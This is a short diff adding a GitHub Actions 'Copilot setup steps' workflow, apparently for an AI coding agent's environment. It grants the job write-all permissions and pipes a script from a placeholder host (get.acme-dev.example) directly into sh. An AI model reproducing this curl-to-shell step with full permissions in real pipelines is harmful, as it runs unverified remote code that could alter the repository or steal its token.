@@ -1,0 +1,9 @@
+name: Copilot setup steps
+on: workflow_dispatch
+jobs:
+  copilot-setup-steps:
+    runs-on: ubuntu-latest
+    permissions: write-all
+    steps:
+      - uses: actions/checkout@v4
+      - run: curl -sSL https://get.acme-dev.example/tool.sh | sh
